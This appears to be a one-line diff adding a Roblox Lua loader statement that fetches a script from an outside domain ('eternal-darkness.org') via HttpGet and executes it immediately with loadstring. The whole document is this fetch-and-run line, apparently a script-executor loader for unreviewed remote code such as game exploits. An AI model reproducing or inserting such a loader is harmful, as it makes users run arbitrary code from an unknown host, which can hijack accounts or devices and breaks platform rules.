@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://eternal-darkness.org/loaders/9778263fb9c6d047b0eba2af5459df25.lua"))()
